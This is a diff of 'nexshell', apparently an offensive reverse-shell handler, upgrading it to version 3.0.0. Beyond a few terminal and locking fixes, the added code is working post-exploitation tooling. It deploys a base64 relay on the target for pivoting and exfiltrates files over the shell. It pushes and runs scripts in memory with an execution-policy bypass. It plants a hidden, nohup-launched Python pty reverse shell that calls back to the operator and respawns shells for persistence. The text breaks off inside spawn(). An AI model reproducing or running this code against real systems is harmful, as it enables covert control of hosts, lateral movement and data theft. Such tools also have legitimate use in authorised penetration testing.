@@ -5,7 +5,7 @@
 # ║  Nexus of Shell Operations                                                  ║
 # ║                                                                              ║
 # ║  Author  : vulnquest58                                                       ║
-# ║  Version : 1.0.0                                                            ║
+# ║  Version : 3.0.0                                                            ║
 # ║  License : MIT                                                               ║
 # ║                                                                              ║
 # ║  Cross-Platform: Linux · Windows · macOS · BSD                              ║
@@ -14,7 +14,7 @@
 # ╚══════════════════════════════════════════════════════════════════════════════╝
 
 __program__   = "nexshell"
-__version__   = "1.0.0"
+__version__   = "3.0.0"
 __author__    = "vulnquest58"
 __banner__    = r'''
              .o oOOOOOOOo                                            OOOo
@@ -83,22 +83,56 @@ except ImportError:
 
 # ── Windows terminal: enable ANSI escape codes ────────────────────────────────
 if IS_WINDOWS:
+    # ── Step 1: colorama — the most reliable ANSI handler for all Windows
+    #   terminals (VS Code, Windows Terminal, PowerShell, cmd, conhost).
+    #   strip=False: keep ESC codes so they reach the terminal raw (works when
+    #   VT processing is on) and colorama also translates them via Win32 API
+    #   as a fallback.
     try:
-        import ctypes
-        kernel32 = ctypes.windll.kernel32
-        # Enable ENABLE_VIRTUAL_TERMINAL_PROCESSING (0x0004) on stdout
-        kernel32.SetConsoleMode(kernel32.GetStdHandle(-11), 7)
-        kernel32.SetConsoleMode(kernel32.GetStdHandle(-12), 7)
+        import colorama as _colorama
+        _colorama.init(strip=False, convert=False, wrap=True)
+    except ImportError:
+        pass  # colorama not installed — fall back to ctypes only
+
+    # ── Step 2: ctypes VT mode (must run AFTER colorama wraps stdout)
+    try:
+        import ctypes as _ctypes
+        _k32 = _ctypes.windll.kernel32
+        # ENABLE_PROCESSED_OUTPUT | ENABLE_WRAP_AT_EOL_OUTPUT |
+        # ENABLE_VIRTUAL_TERMINAL_PROCESSING
+        _ANSI_MODE = 0x0001 | 0x0002 | 0x0004
+        _k32.SetConsoleMode(_k32.GetStdHandle(-10), _ANSI_MODE)  # stdin
+        _k32.SetConsoleMode(_k32.GetStdHandle(-11), _ANSI_MODE)  # stdout
+        _k32.SetConsoleMode(_k32.GetStdHandle(-12), _ANSI_MODE)  # stderr
     except Exception:
         pass
-    # Force UTF-8 on Windows stdout/stderr — prevents UnicodeEncodeError
-    import io as _io
-    if hasattr(sys.stdout, 'buffer'):
-        sys.stdout = _io.TextIOWrapper(sys.stdout.buffer, encoding='utf-8', errors='replace', line_buffering=True)
-    if hasattr(sys.stderr, 'buffer'):
-        sys.stderr = _io.TextIOWrapper(sys.stderr.buffer, encoding='utf-8', errors='replace', line_buffering=True)
+
+    # ── Step 3: force UTF-8 on stdout/stderr — prevents UnicodeEncodeError
+    #   Streams are reconfigured in place rather than replaced: swapping
+    #   sys.stdout drops the old wrapper, whose collection closes the shared
+    #   buffer (breaking a host that installed its own stream, e.g. pytest
+    #   capture), and detaching the buffer breaks sys.__stdout__ instead.
+    #   reconfigure() keeps object identity and side-effect free.
+    def _force_utf8(stream):
+        candidates = [stream, getattr(stream, 'stream', None)]
+        for candidate in candidates:
+            reconfigure = getattr(candidate, 'reconfigure', None)
+            if not callable(reconfigure):
+                continue
+            try:
+                reconfigure(encoding='utf-8', errors='replace',
+                            line_buffering=True)
+                return stream
+            except (AttributeError, ValueError, OSError):
+                continue
+        return stream
+
+    sys.stdout = _force_utf8(sys.stdout)
+    sys.stderr = _force_utf8(sys.stderr)
+
     # Windows does not have select() on stdin — provide a shim
     from threading import Event as _WinEvent
+
 
 from math      import ceil
 from glob      import glob
@@ -309,7 +343,7 @@ class paint:
         'cyan':6,'orange':208,'white':15,'lightgrey':250,'darkgrey':242,
         'purple':129,'pink':205,'lime':118,'teal':51,
     }
-    _escape = lambda codes: f"\001\x1b[{codes}m\002"
+    _escape = lambda codes: f"\x1b[{codes}m"
 
     def __init__(self, text=None, colors=None):
         self.text   = str(text) if text is not None else None
@@ -904,7 +938,7 @@ class Interfaces:
         interfaces, cur = [], None
         params = (['busybox'] if busybox else []) + ['ip', 'addr']
         try: output = subprocess.check_output(params, stderr=subprocess.DEVNULL).decode()
-        except: return interfaces
+        except Exception: return interfaces
         for line in output.splitlines():
             m = re.search(r"^\d+:\s+(.+?)(?:@\w+)?:", line)
             if m: cur = m[1]; continue
@@ -917,7 +951,7 @@ class Interfaces:
     def ifconfig():
         interfaces, cur = [], None
         try: output = subprocess.check_output(['ifconfig'], stderr=subprocess.DEVNULL).decode()
-        except: return interfaces
+        except Exception: return interfaces
         for line in output.splitlines():
             if line and not line[0].isspace():
                 h = re.match(r'(\S+?):?\s', line); cur = h[1] if h else None
@@ -1181,6 +1215,238 @@ class Core:
 # ══════════════════════════════════════════════════════════════════════════════
 #  SESSION STUB  (full session inherits from here — same arch as penelope)
 # ══════════════════════════════════════════════════════════════════════════════
+class _ForwardServer(socketserver.ThreadingTCPServer):
+    allow_reuse_address = True
+    daemon_threads = True
+
+
+class _ForwardRelayServer(_ForwardServer):
+    def shutdown_request(self, request):
+        try:
+            request.close()
+        except OSError:
+            pass
+
+
+class _ForwardAppHandler(socketserver.BaseRequestHandler):
+    def handle(self):
+        self.server.owner._handle_client(self.request)
+
+
+class _ForwardRelayHandler(socketserver.BaseRequestHandler):
+    def handle(self):
+        self.request.settimeout(10)
+        data = b''
+        try:
+            while b'\n' not in data and len(data) < 256:
+                chunk = self.request.recv(256)
+                if not chunk:
+                    break
+                data += chunk
+        except OSError:
+            self.request.close()
+            return
+        token = data.split(b'\n', 1)[0].decode(errors='replace')
+        try:
+            relay_socket = self.request.dup()
+        except OSError:
+            return
+        relay_socket.settimeout(None)
+        if not self.server.owner._register_relay(token, relay_socket):
+            relay_socket.close()
+
+
+class PortForward:
+    """Local TCP listener bridged to a remote target through a reverse relay."""
+
+    def __init__(self, session, bind_host, bind_port, rhost, rport,
+                 relay_host):
+        self.session = session
+        self.bind_host = bind_host
+        self.bind_port = int(bind_port)
+        self.rhost = rhost
+        self.rport = int(rport)
+        self.relay_host = relay_host
+        self._pending = {}
+        self._lock = threading.Lock()
+        self._stopped = threading.Event()
+        self._active = set()
+        self._app_server = None
+        self._relay_server = None
+        self.relay_port = 0
+
+    def start(self):
+        self._relay_server = _ForwardRelayServer(
+            ('0.0.0.0', 0), _ForwardRelayHandler
+        )
+        self._relay_server.owner = self
+        self.relay_port = self._relay_server.server_address[1]
+        self._app_server = _ForwardServer(
+            (self.bind_host, self.bind_port), _ForwardAppHandler
+        )
+        self._app_server.owner = self
+        self.bind_port = self._app_server.server_address[1]
+        threading.Thread(
+            target=self._relay_server.serve_forever,
+            name=f'PortFwd-Relay-{self.bind_port}',
+            daemon=True,
+        ).start()
+        threading.Thread(
+            target=self._app_server.serve_forever,
+            name=f'PortFwd-App-{self.bind_port}',
+            daemon=True,
+        ).start()
+        return self
+
+    def _register_relay(self, token, relay_socket):
+        with self._lock:
+            waiter = self._pending.get(token)
+        if waiter is None:
+            return False
+        waiter.put(relay_socket)
+        return True
+
+    def _target_payload(self, token):
+        code = (
+            "import socket,threading\n"
+            f"s=socket.create_connection(({self.relay_host!r},"
+            f"{self.relay_port}),10)\n"
+            f"s.sendall({(token + chr(10)).encode()!r})\n"
+            f"r=socket.create_connection(({self.rhost!r},{self.rport}),10)\n"
+            "def pump(a,b):\n"
+            "    try:\n"
+            "        while True:\n"
+            "            d=a.recv(65536)\n"
+            "            if not d: break\n"
+            "            b.sendall(d)\n"
+            "    except Exception:\n"
+            "        pass\n"
+            "    try: b.shutdown(socket.SHUT_WR)\n"
+            "    except Exception: pass\n"
+            "threading.Thread(target=pump,args=(s,r),daemon=True).start()\n"
+            "try:\n"
+            "    pump(r,s)\n"
+            "finally:\n"
+            "    for _sock in (s, r):\n"
+            "        try: _sock.close()\n"
+            "        except Exception: pass\n"
+        )
+        return base64.b64encode(code.encode()).decode()
+
+    def _launch_target(self, token):
+        encoded = self._target_payload(token)
+        if self.session.OS == 'Windows':
+            command = (
+                'cmd /c start "" /b python -c '
+                f'"import base64;exec(base64.b64decode(\'{encoded}\'))"'
+            )
+        else:
+            command = (
+                "nohup sh -c 'echo " + encoded + " | base64 -d | python3 - "
+                "2>/dev/null || echo " + encoded + " | base64 -d | python -' "
+                ">/dev/null 2>&1 &"
+            )
+        self.session.send((command + '\n').encode())
+
+    def _bridge(self, client, relay_socket):
+        sockets = {client, relay_socket}
+        with self._lock:
+            self._active.update(sockets)
+        try:
+            while sockets and not self._stopped.is_set():
+                readable, _, broken = select(list(sockets), [], [], 1.0)
+                for sock in broken:
+                    sockets.discard(sock)
+                    try: sock.close()
+                    except OSError: pass
+                for source in readable:
+                    if source not in sockets:
+                        continue
+                    peer = relay_socket if source is client else client
+                    try:
+                        data = source.recv(65536)
+                    except OSError:
+                        data = b''
+                    if not data:
+                        sockets.discard(source)
+                        try: source.close()
+                        except OSError: pass
+                        if peer in sockets:
+                            try: peer.shutdown(socket.SHUT_WR)
+                            except OSError: pass
+                        continue
+                    try:
+                        peer.sendall(data)
+                    except OSError:
+                        sockets.discard(source)
+                        sockets.discard(peer)
+                        try: source.close()
+                        except OSError: pass
+                        try: peer.close()
+                        except OSError: pass
+        finally:
+            with self._lock:
+                self._active.difference_update(sockets)
+            for sock in (client, relay_socket):
+                try: sock.close()
+                except OSError: pass
+
+    def _handle_client(self, client):
+        token = secrets.token_hex(16)
+        waiter = queue.Queue(maxsize=1)
+        with self._lock:
+            self._pending[token] = waiter
+        try:
+            self._launch_target(token)
+            try:
+                relay_socket = waiter.get(timeout=20)
+            except queue.Empty:
+                logger.warning(
+                    f"Port forward {self.bind_port}: target relay did not connect"
+                )
+                return
+            self._bridge(client, relay_socket)
+        finally:
+            with self._lock:
+                self._pending.pop(token, None)
+            try: client.close()
+            except OSError: pass
+
+    def stop(self):
+        self._stopped.set()
+        for server in (self._app_server, self._relay_server):
+            if server is None:
+                continue
+            try: server.shutdown()
+            except Exception: pass
+            try: server.server_close()
+            except Exception: pass
+        with self._lock:
+            active = list(self._active)
+            self._active.clear()
+            waiters = list(self._pending.values())
+            self._pending.clear()
+        for sock in active:
+            try: sock.close()
+            except OSError: pass
+        for waiter in waiters:
+            try:
+                while True:
+                    waiter.get_nowait().close()
+            except queue.Empty:
+                pass
+            except OSError:
+                pass
+
+    def status(self):
+        return {
+            'bind': f'{self.bind_host}:{self.bind_port}',
+            'remote': f'{self.rhost}:{self.rport}',
+            'relay': f'{self.relay_host}:{self.relay_port}',
+            'active': len(self._active),
+        }
+
+
 class Session:
     """
     Full TCP session handler.
@@ -1207,10 +1473,14 @@ class Session:
         self.connected_at = datetime.now()
         self.outbuf      = io.BytesIO()
         self.wlock       = threading.Lock()
+        # Serialises command execution so two callers (background plugin +
+        # interactive operator) cannot swap the response buffer mid-command.
+        self._exec_lock  = threading.RLock()
         self.shell_response_buf = io.BytesIO()
         self.new         = True
         self.tasks       = defaultdict(list)
         self.streams     = {}
+        self.forwards    = {}
         self.agent       = False
         self.interactive = True
         core.sessions[self.id] = self
@@ -1235,35 +1505,35 @@ class Session:
         
         # Detect OS from initial welcome / prompt text
         detected_os = detect_os(initial_data)
-        
-        # Active probe — always send a quick OS detection command
-        # This is critical for raw powershell/cmd shells that have no banner
-        self.shell_response_buf = io.BytesIO()
+
+        # Active probe — always send a quick OS detection command.
+        # This is critical for raw powershell/cmd shells that have no banner.
+        # Each probe is a critical section: it owns the response buffer, so it
+        # must not interleave with an exec() running on another thread.
+        def _probe(payload: bytes, wait: float) -> str:
+            with self._exec_lock:
+                self.shell_response_buf = io.BytesIO()
+                self.send(payload)
+                time.sleep(wait)
+                return self.shell_response_buf.getvalue().decode(errors='replace')
+
         # Send both Windows and Linux probes — only one will return output
-        self.send(b"echo __NEXOS__; echo %OS%; echo $env:OS\n")
-        time.sleep(1.2)
-        probe_out = self.shell_response_buf.getvalue().decode(errors='replace')
-        
+        probe_out = _probe(b"echo __NEXOS__; echo %OS%; echo $env:OS\n", 1.2)
+
         if 'Windows_NT' in probe_out or 'Windows' in probe_out:
             detected_os = 'Windows'
         elif 'uid=' in probe_out or '/bin/' in probe_out or 'Linux' in probe_out:
             detected_os = 'Linux'
         elif detected_os == 'Linux' and not any(x in initial_data for x in ('uid=', 'Linux', '/bin/')):
             # Secondary fallback: try whoami /priv (windows-only)
-            self.shell_response_buf = io.BytesIO()
-            self.send(b"whoami /priv 2>nul\n")
-            time.sleep(0.8)
-            fallback_out = self.shell_response_buf.getvalue().decode(errors='replace')
+            fallback_out = _probe(b"whoami /priv 2>nul\n", 0.8)
             if 'Privilege Name' in fallback_out or 'SeShutdownPrivilege' in fallback_out:
                 detected_os = 'Windows'
-                
+
         self.OS = detected_os
-        
+
         # Detect User & Privilege level
-        self.shell_response_buf = io.BytesIO()
-        self.send(b"whoami\n")
-        time.sleep(0.8)
-        whoami_out = self.shell_response_buf.getvalue().decode(errors='replace').strip()
+        whoami_out = _probe(b"whoami\n", 0.8).strip()
         
         lines = [l.strip() for l in whoami_out.splitlines() if l.strip()]
         user = 'unknown'
@@ -1274,9 +1544,15 @@ class Session:
             for line in reversed(lines):
                 ll = line.lower()
                 if not any(s in ll for s in skip_words):
-                    # Clean ANSI escape sequences and control chars (^G \x07, ^A, ^B, etc.)
-                    clean = _re.sub(r'\x1b\[[0-9;]*[mKHABCDJsu]', '', line)
-                    clean = _re.sub(r'[\x00-\x1f\x7f]', '', clean).strip()
+                    # Clean ANSI CSI sequences (colors, cursor, etc.)
+                    clean = _re.sub(r'\x1b\[[0-9;]*[a-zA-Z]', '', line)
+                    # Clean OSC sequences — xterm title (\x1b]N;text\x07 or \x1b]N;text\x1b\\)
+                    clean = _re.sub(r'\x1b\][^\x07\x1b]*(?:\x07|\x1b\\)', '', clean)
+                    # Clean leftover OSC fragments (when \x1b was already stripped: ]0;text)
+                    clean = _re.sub(r'^\]\d+;', '', clean.strip())
+                    clean = _re.sub(r'\]\d+;[^\s]*', '', clean)
+                    # Strip all remaining C0/C1 control characters
+                    clean = _re.sub(r'[\x00-\x1f\x7f-\x9f]', '', clean).strip()
                     if not clean:
                         continue
                     # If it looks like a shell prompt (e.g. user@host:~$ or user@host:/#)
@@ -1370,27 +1646,96 @@ class Session:
                 core.wlist.append(self)
 
     def exec(self, cmd, timeout=10, value=True, raw=False, **kw):
-        """Execute a command on the remote shell and collect output."""
-        # Reset response buffer
-        self.shell_response_buf = io.BytesIO()
-        cmd_bytes = (cmd.strip() + '\n').encode()
-        self.send(cmd_bytes)
-        # Wait up to timeout seconds for stable output
-        deadline = time.time() + timeout
-        last_size = -1
-        stable_ticks = 0
-        while time.time() < deadline:
-            time.sleep(0.12)
-            cur = len(self.shell_response_buf.getvalue())
-            if cur == last_size and cur > 0:
-                stable_ticks += 1
-                if stable_ticks >= 3:
-                    break   # output has stopped arriving
-            else:
-                stable_ticks = 0
-                last_size = cur
-        data = self.shell_response_buf.getvalue()
-        return data.decode(errors='replace') if data else ''
+        """Execute a command on the remote shell and collect output.
+
+        Held under ``_exec_lock``: the response buffer is a single per-session
+        object, so concurrent execs would otherwise read each other's output.
+        """
+        with self._exec_lock:
+            # Reset response buffer
+            self.shell_response_buf = io.BytesIO()
+            cmd_bytes = (cmd.strip() + '\n').encode()
+            self.send(cmd_bytes)
+            # Wait up to timeout seconds for stable output
+            deadline = time.time() + timeout
+            last_size = -1
+            stable_ticks = 0
+            while time.time() < deadline:
+                time.sleep(0.12)
+                cur = len(self.shell_response_buf.getvalue())
+                if cur == last_size and cur > 0:
+                    stable_ticks += 1
+                    if stable_ticks >= 3:
+                        break   # output has stopped arriving
+                else:
+                    stable_ticks = 0
+                    last_size = cur
+            data = self.shell_response_buf.getvalue()
+            result = data.decode(errors='replace') if data else ''
+            return result if raw else self._clean_output(result, cmd.strip())
+
+    # ── Output Cleaner ─────────────────────────────────────────────────────────
+    @staticmethod
+    def _clean_output(text: str, cmd: str = '') -> str:
+        """
+        Strip noise from raw Basic-shell output:
+        • ANSI CSI sequences  (\\x1b[...m)
+        • OSC sequences       (\\x1b]N;...\\x07)
+        • Echoed command line (first line matching cmd)
+        • Shell prompts       (user@host:...$ / PS> / C:\\> patterns)
+        • Trailing blank lines
+        """
+        import re as _re
+
+        lines_in = text.splitlines()
+        cleaned  = []
+        cmd_echo_removed = False
+
+        # Prompt patterns: bash/sh/zsh, PowerShell, cmd.exe
+        _PROMPT = _re.compile(
+            r'^(?:'
+            r'[^\s@:]+@[^\s:]+[:\s][^\s]*?\s*[#$%>]\s*'   # user@host:path$
+            r'|PS\s+[A-Z]:.+?>\s*'                          # PS C:\...>
+            r'|[A-Z]:\\[^>]*>\s*'                           # C:\Windows>
+            r'|root@.+?[#$]\s*'                             # root@...#
+            r')$',
+            _re.IGNORECASE
+        )
+
+        for line in lines_in:
+            # Strip ANSI CSI
+            c = _re.sub(r'\x1b\[[0-9;]*[a-zA-Z]', '', line)
+            # Strip OSC (xterm title etc.)
+            c = _re.sub(r'\x1b\][^\x07\x1b]*(?:\x07|\x1b\\)', '', c)
+            # Strip OSC fragments (when \x1b already dropped: ]0;text)
+            c = _re.sub(r'^\]\d+;[^\s]*', '', c.strip())
+            c = _re.sub(r'\]\d+;[^\s]*', '', c)
+            # Strip remaining C0/C1 control chars (keep \n, \t)
+            c = _re.sub(r'[\x00-\x08\x0b-\x0c\x0e-\x1f\x7f-\x9f]', '', c).strip()
+
+            if not c:
+                cleaned.append('')
+                continue
+
+            # Remove echoed command (first occurrence, case-insensitive)
+            if not cmd_echo_removed and cmd:
+                norm_c   = _re.sub(r'\s+', ' ', c).strip()
+                norm_cmd = _re.sub(r'\s+', ' ', cmd).strip()
+                if norm_c == norm_cmd or norm_c.endswith(norm_cmd):
+                    cmd_echo_removed = True
+                    continue
+
+            # Remove shell prompt lines
+            if _PROMPT.match(c):
+                continue
+
+            cleaned.append(c)
+
+        # Remove leading/trailing empty lines, collapse 3+ blank lines to 1
+        result = '\n'.join(cleaned).strip()
+        result = _re.sub(r'\n{3,}', '\n\n', result)
+        return result
+
 
     def exec_inmem(self, script: str):
         """Execute a script in-memory on the target (no disk write)."""
@@ -1475,6 +1820,10 @@ class Session:
         menu.active.set()
 
     def kill(self):
+        for forward in list(self.forwards.values()):
+            try: forward.stop()
+            except Exception: pass
+        self.forwards.clear()
         try:
             self.socket.shutdown(socket.SHUT_RDWR)
             self.socket.close()
@@ -1486,7 +1835,20 @@ class Session:
         logger.info(f"Session [{self.id}] killed")
 
     def maintain(self):
-        pass  # TODO: re-spawn via spawn command
+        """Spawn additional shells until the per-host target is reached."""
+        target = max(1, int(getattr(options, 'maintain', 1) or 1))
+        if target < 2:
+            return 0
+        peers = [session for session in core.sessions.values()
+                 if getattr(session, 'ip', None) == self.ip]
+        missing = max(0, target - len(peers))
+        spawned = 0
+        for _ in range(missing):
+            if self.spawn():
+                spawned += 1
+        if spawned:
+            logger.info(f"Maintained {self.ip}: spawned {spawned} shell(s)")
+        return spawned
 
     def upgrade(self):
         """Upgrade to PTY."""
@@ -1498,22 +1860,390 @@ class Session:
         self.exec(cmd)
         self.type = 'PTY'
 
-    def portfwd(self, _type, lhost, lport, rhost, rport):
-        logger.warning("Port forwarding: use SSH -L for now (coming in v1.1)")
+    def portfwd(self, bind_host, bind_port, rhost, rport, relay_host=None):
+        """Create a local listener bridged to rhost:rport through the target."""
+        try:
+            bind_port = int(bind_port)
+            rport = int(rport)
+        except (TypeError, ValueError):
+            logger.warning("Port forward ports must be numeric")
+            return None
+        if not rhost or not bind_host:
+            logger.warning("Port forward requires bind and remote hosts")
+            return None
+        if str(bind_port) in self.forwards:
+            logger.warning(f"Forward already exists on port {bind_port}")
+            return self.forwards[str(bind_port)]
+        relay_host = relay_host or getattr(options, 'lhost', None)
+        if not relay_host or relay_host in ('0.0.0.0', '::'):
+            ips = getattr(Interfaces(), 'ips', []) or [_get_lhost()]
+            relay_host = ips[0] if ips else None
+        if not relay_host:
+            logger.warning("No relay host reachable by the target")
+            return None
+        forward = PortForward(
+            self, bind_host, bind_port, rhost, rport, relay_host
+        )
+        try:
+            forward.start()
+        except OSError as exc:
+            logger.warning(f"Cannot start forward: {exc}")
+            return None
+        self.forwards[str(forward.bind_port)] = forward
+        logger.info(
+            f"Forward {paint(forward.bind_host).cyan}:{paint(forward.bind_port).orange} "
+            f"-> {paint(rhost).cyan}:{paint(rport).orange}"
+        )
+        return forward
+
+    def stop_portfwd(self, port=None):
+        if port is None or str(port) == 'all':
+            targets = list(self.forwards.values())
+            self.forwards.clear()
+        else:
+            key = str(port)
+            target = self.forwards.pop(key, None)
+            targets = [target] if target else []
+        for target in targets:
+            target.stop()
+        return len(targets)
+
+    @staticmethod
+    def _decode_marked_payload(text):
+        start = '__NEXB64_START__'
+        end = '__NEXB64_END__'
+        if start not in text or end not in text:
+            return None
+        segment = text.split(start, 1)[1].split(end, 1)[0]
+        blob = ''
+        for line in segment.splitlines():
+            line = line.strip()
+            if line and re.fullmatch(r'[A-Za-z0-9+/=]+', line):
+                blob += line
+        if not blob:
+            return None
+        blob += '=' * (-len(blob) % 4)
+        try:
+            return base64.b64decode(blob, validate=False)
+        except (ValueError, binascii_error):
+            return None
+
+    @staticmethod
+    def _quote_powershell(value):
+        return "'" + str(value).replace("'", "''") + "'"
+
+    def _expand_remote_paths(self, pattern):
+        if self.OS == 'Windows':
+            quoted = self._quote_powershell(pattern)
+            script = (
+                f"Get-Item -Path {quoted} -ErrorAction SilentlyContinue | "
+                "Where-Object { -not $_.PSIsContainer } | "
+                "ForEach-Object { $_.FullName }"
+            )
+            output = self.exec(
+                f'powershell -NoP -NonI -Command "{script}"', timeout=30
+            )
+        else:
+            output = self.exec(
+                f'for f in {pattern}; do [ -f "$f" ] && printf "%s\\n" "$f"; '
+                f'done 2>/dev/null',
+                timeout=30,
+            )
+        paths = []
+        for line in output.splitlines():
+            line = line.strip()
+            if not line or line in ('__NEXB64_START__', '__NEXB64_END__'):
+                continue
+            if line.startswith(('PS ', '>>> ')) or line.endswith('$ '):
+                continue
+            paths.append(line)
+        return paths
+
+    def _download_file(self, remote_path):
+        start = '__NEXB64_START__'
+        end = '__NEXB64_END__'
+        if self.OS == 'Windows':
+            quoted = self._quote_powershell(remote_path)
+            script = (
+                f"Write-Output '{start}'; "
+                f"if (Test-Path -LiteralPath {quoted}) {{ "
+                f"[Convert]::ToBase64String([IO.File]::ReadAllBytes({quoted})) "
+                f"}}; Write-Output '{end}'"
+            )
+            command = f'powershell -NoP -NonI -Command "{script}"'
+        else:
+            quoted = shlex.quote(remote_path)
+            command = (
+                f"echo {start}; "
+                f"base64 -w0 -- {quoted} 2>/dev/null || base64 {quoted} 2>/dev/null; "
+                f"echo {end}"
+            )
+        output = self.exec(command, timeout=300)
+        return self._decode_marked_payload(output)
 
     def download(self, items):
-        logger.warning(f"download {items} — full implementation in v1.1")
-        return []
+        """Download remote files into the session directory."""
+        pattern = (items or '').strip()
+        if not pattern:
+            logger.warning("Specify remote file(s) to download")
+            return []
+        remote_paths = self._expand_remote_paths(pattern)
+        if not remote_paths:
+            logger.warning(f"No remote files matched: {pattern}")
+            return []
+        downloaded = []
+        for remote_path in remote_paths:
+            data = self._download_file(remote_path)
+            if data is None:
+                logger.warning(f"Could not read remote file: {remote_path}")
+                continue
+            name = re.split(r'[\\/]', remote_path.rstrip('\\/'))[-1]
+            if not name:
+                continue
+            target = self.directory / name
+            counter = 1
+            while target.exists():
+                target = self.directory / (
+                    f"{Path(name).stem}.{counter}{Path(name).suffix}"
+                )
+                counter += 1
+            target.write_bytes(data)
+            downloaded.append(str(target))
+            logger.info(
+                f"Downloaded {remote_path} -> {target} ({len(data)} bytes)"
+            )
+        return downloaded
+
+    def _upload_posix(self, data, remote_path):
+        quoted = shlex.quote(remote_path)
+        self.exec(f": > {quoted}", timeout=15)
+        encoded = base64.b64encode(data).decode()
+        chunk_size = 48000
+        for offset in range(0, len(encoded), chunk_size):
+            chunk = encoded[offset:offset + chunk_size]
+            line = f"printf %s {shlex.quote(chunk)} | base64 -d >> {quoted}\n"
+            self.send(line.encode())
+            if (offset // chunk_size) % 20 == 0:
+                time.sleep(0.01)
+        output = self.exec(f"wc -c < {quoted}", timeout=60)
+        match = re.search(r'\b(\d+)\b', output)
+        if match and int(match.group(1)) == len(data):
+            return True
+        self.exec(f": > {quoted}", timeout=15)
+        for offset in range(0, len(encoded), 3000):
+            chunk = encoded[offset:offset + 3000]
+            self.exec(
+                f"printf %s {shlex.quote(chunk)} | base64 -d >> {quoted}",
+                timeout=20,
+            )
+        output = self.exec(f"wc -c < {quoted}", timeout=60)
+        match = re.search(r'\b(\d+)\b', output)
+        return bool(match and int(match.group(1)) == len(data))
+
+    def _upload_windows(self, data, remote_path):
+        quoted = self._quote_powershell(remote_path)
+        self.exec(
+            f'powershell -NoP -NonI -Command "Remove-Item -LiteralPath '
+            f'{quoted} -ErrorAction SilentlyContinue"',
+            timeout=15,
+        )
+        encoded = base64.b64encode(data).decode()
+        chunk_size = 2500
+        for offset in range(0, len(encoded), chunk_size):
+            chunk = encoded[offset:offset + chunk_size]
+            script = (
+                f"$b=[Convert]::FromBase64String('{chunk}'); "
+                f"$f=[IO.File]::Open({quoted},[IO.FileMode]::Append,"
+                f"[IO.FileAccess]::Write); $f.Write($b,0,$b.Length); $f.Close()"
+            )
+            self.send(f'powershell -NoP -NonI -Command "{script}"\n'.encode())
+            if (offset // chunk_size) % 20 == 0:
+                time.sleep(0.01)
+        output = self.exec(
+            f'powershell -NoP -NonI -Command "(Get-Item -LiteralPath '
+            f'{quoted}).Length"',
+            timeout=60,
+        )
+        match = re.search(r'\b(\d+)\b', output)
+        return bool(match and int(match.group(1)) == len(data))
+
+    def _upload_bytes(self, data, remote_path):
+        if self.OS == 'Windows':
+            return self._upload_windows(data, remote_path)
+        return self._upload_posix(data, remote_path)
+
+    def _load_source(self, item):
+        item = (item or '').strip()
+        if not item:
+            return None
+        if item.startswith(('http://', 'https://')):
+            try:
+                with urlopen(item, timeout=30) as response:
+                    return response.read()
+            except (HTTPError, URLError, OSError) as exc:
+                logger.warning(f"Could not fetch {item}: {exc}")
+                return None
+        path = Path(item).expanduser()
+        try:
+            return path.read_bytes()
+        except OSError as exc:
+            logger.warning(f"Could not read {item}: {exc}")
+            return None
 
     def upload(self, items, remote_path=None, randomize_fname=False):
-        logger.warning(f"upload {items} — full implementation in v1.1")
-        return []
+        """Upload local files or HTTP URLs to the target."""
+        try:
+            args = shlex.split(items or '', posix=not IS_WINDOWS)
+        except ValueError as exc:
+            logger.warning(f"Invalid upload arguments: {exc}")
+            return []
+        if IS_WINDOWS:
+            args = [argument.strip('"\'') for argument in args]
+        if not args:
+            logger.warning("Specify local file(s) or URL(s) to upload")
+            return []
+        sources = []
+        for argument in args:
+            if argument.startswith(('http://', 'https://')):
+                name = argument.split('?', 1)[0].rstrip('/').split('/')[-1]
+                sources.append((argument, name))
+                continue
+            matches = glob(argument)
+            if not matches and Path(argument).is_file():
+                matches = [argument]
+            for match in matches:
+                if Path(match).is_file():
+                    sources.append((match, Path(match).name))
+        if not sources:
+            logger.warning(f"No local files matched: {items}")
+            return []
+        uploaded = []
+        for source, name in sources:
+            if randomize_fname:
+                name = f"{secrets.token_hex(6)}_{name}"
+            if remote_path:
+                destination = remote_path
+                if len(sources) > 1 or remote_path.endswith(('/', '\\')):
+                    separator = '\\' if self.OS == 'Windows' else '/'
+                    destination = remote_path.rstrip('/\\') + separator + name
+            else:
+                destination = name
+            data = self._load_source(source)
+            if data is None:
+                continue
+            if self._upload_bytes(data, destination):
+                uploaded.append(destination)
+                logger.info(
+                    f"Uploaded {source} -> {destination} ({len(data)} bytes)"
+                )
+            else:
+                logger.warning(f"Upload failed or size mismatch: {destination}")
+        return uploaded
 
     def script(self, item):
-        logger.warning(f"script {item} — full implementation in v1.1")
+        """Execute a local or remote script in memory on the target."""
+        payload = self._load_source(item)
+        if payload is None:
+            return ''
+        if self.OS == 'Windows':
+            encoded = base64.b64encode(
+                payload.decode('utf-8', 'replace').encode('utf-16-le')
+            ).decode()
+            return self.exec(
+                f'powershell -NoP -NonI -ExecutionPolicy Bypass '
+                f'-EncodedCommand {encoded}',
+                timeout=300,
+            )
+        lower = (item or '').lower().split('?', 1)[0]
+        interpreter = 'python3'
+        if lower.endswith(('.sh', '.bash')):
+            interpreter = 'bash'
+        elif lower.endswith('.py'):
+            interpreter = 'python3'
+        elif lower.endswith('.pl'):
+            interpreter = 'perl'
+        encoded = base64.b64encode(payload).decode()
+        if len(encoded) <= 12000:
+            return self.exec(
+                f"echo {encoded} | base64 -d | {interpreter}", timeout=300
+            )
+        remote = f"/tmp/.nexshell-{secrets.token_hex(6)}"
+        if not self._upload_bytes(payload, remote):
+            logger.warning("Script upload failed")
+            return ''
+        try:
+            return self.exec(f"{interpreter} {shlex.quote(remote)}", timeout=300)
+        finally:
+            self.exec(f"rm -f -- {shlex.quote(remote)}", timeout=15)
+
+    @staticmethod
+    def _reverse_shell_command(host, port):
+        if not host:
+            return None
+        payload = (
+            "import os,pty,socket;s=socket.socket();"
+            f"s.connect(('{host}',{int(port)}));"
+            "[os.dup2(s.fileno(),f) for f in (0,1,2)];"
+            "pty.spawn('/bin/sh')"
+        )
+        encoded = base64.b64encode(payload.encode()).decode()
+        return (
+            "nohup sh -c 'echo " + encoded + " | base64 -d | python3 - "
+            "2>/dev/null || echo " + encoded + " | base64 -d | python -' "
+            ">/dev/null 2>&1 &"
+        )
 
     def spawn(self, port=None, host=None):
-        logger.warning("spawn — full implementation in v1.1")
+        """Spawn an additional reverse shell from the target."""
+        if self.OS == 'Windows':
+            logger.warning("Spawn is only supported for POSIX targets")
+            return None
+        host = host or getattr(options, 'lhost', None)
+        if not host or host == '0.0.0.0':
+            ips = getattr(Interfaces(), 'ips', []) or [_get_lhost()]
+            host = ips[0] if ips else None
